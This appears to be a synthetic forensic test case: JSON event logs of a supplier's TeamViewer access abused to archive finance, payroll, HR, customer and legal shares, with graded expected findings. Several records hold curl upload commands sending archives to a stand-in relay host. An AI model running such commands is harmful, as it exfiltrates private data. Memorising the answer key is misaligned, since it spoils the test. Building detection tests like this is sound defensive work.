@@ -1,0 +1,445 @@
+{
+ "file": "trawl-case/1",
+ "id": "cedar",
+ "about": "The IT supplier's remote channel is turned against the customer: night sessions, shares archived with 7-Zip and sent out a little at a time, no malware.",
+ "why_new": "A supplier's access abused (not a guessed TeamViewer password), reached on to the server from WS01, with slow collection over several nights using only ordinary tools.",
+ "records": [
+  {
+   "kind": "file",
+   "t": "2024-05-14 10:00:00",
+   "path": "C:\\Program Files\\7-Zip\\7z.exe",
+   "size": 560000
+  },
+  {
+   "kind": "file",
+   "t": "2025-11-03 10:12:00",
+   "path": "C:\\Example Ltd\\IT\\server-accounts.xlsx",
+   "size": 38400
+  },
+  {
+   "kind": "file",
+   "t": "2025-12-19 16:05:00",
+   "path": "C:\\Example Ltd\\Finance\\2025\\Year end accounts 2025.xlsx",
+   "size": 2450000
+  },
+  {
+   "kind": "file",
+   "t": "2026-02-27 17:20:00",
+   "path": "C:\\Example Ltd\\Payroll\\2026\\February payrun.xlsx",
+   "size": 612000
+  },
+  {
+   "kind": "sign-in",
+   "t": "2026-03-02 08:46:00",
+   "who": "j.example",
+   "how": "network",
+   "address": "10.0.0.21"
+  },
+  {
+   "kind": "sign-in",
+   "t": "2026-03-02 08:52:00",
+   "who": "s.sample",
+   "how": "network",
+   "address": "10.0.0.22"
+  },
+  {
+   "kind": "sign-in",
+   "t": "2026-03-03 09:30:00",
+   "who": "Administrator",
+   "how": "remote desktop",
+   "address": "10.0.0.15",
+   "until": "2026-03-03 10:05:00"
+  },
+  {
+   "kind": "program",
+   "t": "2026-03-03 09:34:00",
+   "who": "Administrator",
+   "path": "C:\\Windows\\System32\\mmc.exe",
+   "command": "mmc.exe C:\\Windows\\System32\\services.msc",
+   "parent": "C:\\Windows\\explorer.exe"
+  },
+  {
+   "kind": "teamviewer",
+   "t": "2026-03-03 14:10:00",
+   "id": "1002003004",
+   "name": "EXAMPLE-IT-SUPPORT",
+   "until": "2026-03-03 14:28:00",
+   "who": "Administrator"
+  },
+  {
+   "kind": "program",
+   "t": "2026-03-03 14:14:00",
+   "who": "Administrator",
+   "path": "C:\\Windows\\System32\\mmc.exe",
+   "command": "mmc.exe C:\\Windows\\System32\\eventvwr.msc",
+   "parent": "C:\\Windows\\explorer.exe"
+  },
+  {
+   "kind": "sign-in",
+   "t": "2026-03-04 08:44:00",
+   "who": "j.example",
+   "how": "network",
+   "address": "10.0.0.21"
+  },
+  {
+   "kind": "opened",
+   "t": "2026-03-04 11:02:00",
+   "who": "s.sample",
+   "path": "C:\\Example Ltd\\Marketing"
+  },
+  {
+   "kind": "teamviewer",
+   "t": "2026-03-04 20:51:00",
+   "id": "1002003004",
+   "name": "EXAMPLE-IT-SUPPORT",
+   "until": "2026-03-04 21:04:00",
+   "who": "Administrator"
+  },
+  {
+   "kind": "opened",
+   "t": "2026-03-04 20:55:00",
+   "who": "Administrator",
+   "path": "C:\\Example Ltd\\IT"
+  },
+  {
+   "kind": "opened",
+   "t": "2026-03-04 20:57:00",
+   "who": "Administrator",
+   "path": "C:\\Example Ltd\\IT\\server-accounts.xlsx"
+  },
+  {
+   "kind": "sign-in",
+   "t": "2026-03-04 21:10:00",
+   "who": "Administrator",
+   "how": "remote desktop",
+   "address": "10.0.0.31",
+   "until": "2026-03-04 21:58:00"
+  },
+  {
+   "kind": "program",
+   "t": "2026-03-04 21:13:00",
+   "who": "Administrator",
+   "path": "C:\\Windows\\System32\\cmd.exe",
+   "command": "cmd.exe",
+   "parent": "C:\\Windows\\explorer.exe"
+  },
+  {
+   "kind": "program",
+   "t": "2026-03-04 21:14:00",
+   "who": "Administrator",
+   "path": "C:\\Windows\\System32\\net.exe",
+   "command": "net share"
+  },
+  {
+   "kind": "opened",
+   "t": "2026-03-04 21:18:00",
+   "who": "Administrator",
+   "path": "C:\\Example Ltd\\Finance"
+  },
+  {
+   "kind": "opened",
+   "t": "2026-03-04 21:20:00",
+   "who": "Administrator",
+   "path": "C:\\Example Ltd\\Finance\\2025\\Year end accounts 2025.xlsx"
+  },
+  {
+   "kind": "program",
+   "t": "2026-03-04 21:24:00",
+   "who": "Administrator",
+   "path": "C:\\Program Files\\7-Zip\\7z.exe",
+   "command": "7z.exe a C:\\ProgramData\\SupportSync\\set01.dat \"C:\\Example Ltd\\Finance\""
+  },
+  {
+   "kind": "file",
+   "t": "2026-03-04 21:24:10",
+   "path": "C:\\ProgramData\\SupportSync\\set01.dat",
+   "size": 187000000,
+   "deleted": "2026-03-04 21:52:00"
+  },
+  {
+   "kind": "name-lookup",
+   "t": "2026-03-04 21:33:00",
+   "who": "Administrator",
+   "path": "C:\\Windows\\System32\\curl.exe",
+   "name": "sync.helpdesk-relay.example.net",
+   "address": "198.51.100.77"
+  },
+  {
+   "kind": "program",
+   "t": "2026-03-04 21:33:02",
+   "who": "Administrator",
+   "path": "C:\\Windows\\System32\\curl.exe",
+   "command": "curl.exe --limit-rate 200k -T C:\\ProgramData\\SupportSync\\set01.dat https://sync.helpdesk-relay.example.net/in/"
+  },
+  {
+   "kind": "sent",
+   "t": "2026-03-04 21:33:03",
+   "who": "Administrator",
+   "path": "C:\\Windows\\System32\\curl.exe",
+   "until": "2026-03-04 21:49:00",
+   "out": 188900000,
+   "in": 410000
+  },
+  {
+   "kind": "connection",
+   "t": "2026-03-04 21:33:03",
+   "who": "Administrator",
+   "path": "C:\\Windows\\System32\\curl.exe",
+   "address": "198.51.100.77",
+   "port": 443,
+   "name": "sync.helpdesk-relay.example.net"
+  },
+  {
+   "kind": "sign-in",
+   "t": "2026-03-05 08:47:00",
+   "who": "s.sample",
+   "how": "network",
+   "address": "10.0.0.22"
+  },
+  {
+   "kind": "opened",
+   "t": "2026-03-05 09:15:00",
+   "who": "j.example",
+   "path": "C:\\Example Ltd\\Finance"
+  },
+  {
+   "kind": "program",
+   "t": "2026-03-05 10:20:00",
+   "who": "j.example",
+   "path": "C:\\Windows\\System32\\notepad.exe",
+   "command": "notepad.exe \"C:\\Example Ltd\\Projects\\notes.txt\"",
+   "parent": "C:\\Windows\\explorer.exe"
+  },
+  {
+   "kind": "web-visit",
+   "t": "2026-03-05 12:30:00",
+   "who": "j.example",
+   "url": "https://news.example.org/business",
+   "title": "Business news"
+  },
+  {
+   "kind": "sign-in",
+   "t": "2026-03-05 22:05:00",
+   "who": "Administrator",
+   "how": "remote desktop",
+   "address": "10.0.0.31",
+   "until": "2026-03-05 22:48:00"
+  },
+  {
+   "kind": "opened",
+   "t": "2026-03-05 22:08:00",
+   "who": "Administrator",
+   "path": "C:\\Example Ltd\\Payroll"
+  },
+  {
+   "kind": "opened",
+   "t": "2026-03-05 22:09:00",
+   "who": "Administrator",
+   "path": "C:\\Example Ltd\\Payroll\\2026\\February payrun.xlsx"
+  },
+  {
+   "kind": "program",
+   "t": "2026-03-05 22:12:00",
+   "who": "Administrator",
+   "path": "C:\\Program Files\\7-Zip\\7z.exe",
+   "command": "7z.exe a C:\\ProgramData\\SupportSync\\set02.dat \"C:\\Example Ltd\\Payroll\" \"C:\\Example Ltd\\HR\""
+  },
+  {
+   "kind": "file",
+   "t": "2026-03-05 22:12:08",
+   "path": "C:\\ProgramData\\SupportSync\\set02.dat",
+   "size": 142000000,
+   "deleted": "2026-03-05 22:41:00"
+  },
+  {
+   "kind": "program",
+   "t": "2026-03-05 22:19:00",
+   "who": "Administrator",
+   "path": "C:\\Windows\\System32\\curl.exe",
+   "command": "curl.exe --limit-rate 200k -T C:\\ProgramData\\SupportSync\\set02.dat https://sync.helpdesk-relay.example.net/in/"
+  },
+  {
+   "kind": "sent",
+   "t": "2026-03-05 22:19:01",
+   "who": "Administrator",
+   "path": "C:\\Windows\\System32\\curl.exe",
+   "until": "2026-03-05 22:31:00",
+   "out": 143500000,
+   "in": 300000
+  },
+  {
+   "kind": "connection",
+   "t": "2026-03-05 22:19:01",
+   "who": "Administrator",
+   "path": "C:\\Windows\\System32\\curl.exe",
+   "address": "198.51.100.77",
+   "port": 443,
+   "name": "sync.helpdesk-relay.example.net"
+  },
+  {
+   "kind": "sign-in",
+   "t": "2026-03-06 09:05:00",
+   "who": "Administrator",
+   "how": "remote desktop",
+   "address": "10.0.0.15",
+   "until": "2026-03-06 09:40:00"
+  },
+  {
+   "kind": "program",
+   "t": "2026-03-06 09:09:00",
+   "who": "Administrator",
+   "path": "C:\\Windows\\System32\\Robocopy.exe",
+   "command": "robocopy.exe \"C:\\Example Ltd\\Projects\" \\\\NAS01\\Backups\\Projects-extra /E /R:1"
+  },
+  {
+   "kind": "shared-folder",
+   "t": "2026-03-06 09:09:05",
+   "who": "Administrator",
+   "share": "\\\\NAS01\\Backups"
+  },
+  {
+   "kind": "opened",
+   "t": "2026-03-09 10:40:00",
+   "who": "s.sample",
+   "path": "C:\\Example Ltd\\Customers"
+  },
+  {
+   "kind": "sign-in",
+   "t": "2026-03-09 23:14:00",
+   "who": "Administrator",
+   "how": "remote desktop",
+   "address": "10.0.0.31",
+   "until": "2026-03-10 00:19:00"
+  },
+  {
+   "kind": "opened",
+   "t": "2026-03-09 23:17:00",
+   "who": "Administrator",
+   "path": "C:\\Example Ltd\\Customers"
+  },
+  {
+   "kind": "opened",
+   "t": "2026-03-09 23:21:00",
+   "who": "Administrator",
+   "path": "C:\\Example Ltd\\Legal"
+  },
+  {
+   "kind": "program",
+   "t": "2026-03-09 23:26:00",
+   "who": "Administrator",
+   "path": "C:\\Program Files\\7-Zip\\7z.exe",
+   "command": "7z.exe a C:\\ProgramData\\SupportSync\\set03.dat \"C:\\Example Ltd\\Customers\" \"C:\\Example Ltd\\Legal\""
+  },
+  {
+   "kind": "file",
+   "t": "2026-03-09 23:26:15",
+   "path": "C:\\ProgramData\\SupportSync\\set03.dat",
+   "size": 396000000,
+   "deleted": "2026-03-10 00:12:00"
+  },
+  {
+   "kind": "program",
+   "t": "2026-03-09 23:36:00",
+   "who": "Administrator",
+   "path": "C:\\Windows\\System32\\curl.exe",
+   "command": "curl.exe --limit-rate 200k -T C:\\ProgramData\\SupportSync\\set03.dat https://sync.helpdesk-relay.example.net/in/"
+  },
+  {
+   "kind": "sent",
+   "t": "2026-03-09 23:36:01",
+   "who": "Administrator",
+   "path": "C:\\Windows\\System32\\curl.exe",
+   "until": "2026-03-10 00:09:00",
+   "out": 399800000,
+   "in": 760000
+  },
+  {
+   "kind": "connection",
+   "t": "2026-03-09 23:36:01",
+   "who": "Administrator",
+   "path": "C:\\Windows\\System32\\curl.exe",
+   "address": "198.51.100.77",
+   "port": 443,
+   "name": "sync.helpdesk-relay.example.net"
+  },
+  {
+   "kind": "sign-in",
+   "t": "2026-03-10 08:45:00",
+   "who": "j.example",
+   "how": "network",
+   "address": "10.0.0.21"
+  },
+  {
+   "kind": "program",
+   "t": "2026-03-10 09:50:00",
+   "who": "s.sample",
+   "path": "C:\\Windows\\System32\\notepad.exe",
+   "command": "notepad.exe \"C:\\Example Ltd\\Marketing\\launch list.txt\"",
+   "parent": "C:\\Windows\\explorer.exe"
+  }
+ ],
+ "facts": [
+  {
+   "fact": "On the evening of 4 March somebody connected by TeamViewer with the IT supplier's ID, out of hours, and opened a spreadsheet of server accounts.",
+   "when": "2026-03-04 20:51",
+   "words": [
+    "1002003004[^.]{0,80}(night|evening|out of hours|20:5)",
+    "server-accounts",
+    "(night|evening|out.of.hours)[^.]{0,60}teamviewer",
+    "teamviewer[^.]{0,60}(night|evening|out.of.hours)"
+   ]
+  },
+  {
+   "fact": "The Administrator account then signed in by Remote Desktop from WS01 (10.0.0.31) late at night on 4, 5 and 9 March.",
+   "when": "2026-03-04 21:10",
+   "words": [
+    "10\\.0\\.0\\.31",
+    "WS01"
+   ]
+  },
+  {
+   "fact": "Shared folders including Finance, Payroll, HR, Customers and Legal were packed with 7-Zip into .dat files in C:\\ProgramData\\SupportSync.",
+   "when": "2026-03-04 21:24",
+   "words": [
+    "SupportSync",
+    "set0[123]\\.dat",
+    "7.?zip[^.]{0,60}(finance|payroll|customer)"
+   ]
+  },
+  {
+   "fact": "The archives were uploaded with curl to sync.helpdesk-relay.example.net (198.51.100.77), over 700 MB across three nights.",
+   "when": "2026-03-04 21:33",
+   "words": [
+    "helpdesk-relay",
+    "198\\.51\\.100\\.77",
+    "curl[^.]{0,60}(upload|sent|exfil)"
+   ]
+  },
+  {
+   "fact": "Each archive was deleted after it had been sent.",
+   "when": "2026-03-04 21:52",
+   "words": [
+    "(archives?|\\.dat)[^.]{0,60}(deleted|removed)",
+    "(deleted|removed)[^.]{0,40}(archives?|\\.dat)"
+   ]
+  }
+ ],
+ "ordinary": [
+  {
+   "fact": "The IT supplier connected by TeamViewer in the afternoon of 3 March and looked at the event logs.",
+   "when": "2026-03-03 14:10",
+   "words": [
+    "(afternoon|3 march|03-03|14:1)[^.]{0,80}(teamviewer|supplier)",
+    "(teamviewer|supplier)[^.]{0,80}(afternoon|3 march|03-03|14:1)"
+   ]
+  },
+  {
+   "fact": "The administrator copied the Projects folder to NAS01 with robocopy in office hours on 6 March.",
+   "when": "2026-03-06 09:09",
+   "words": [
+    "Projects-extra",
+    "robocopy"
+   ]
+  }
+ ]
+}
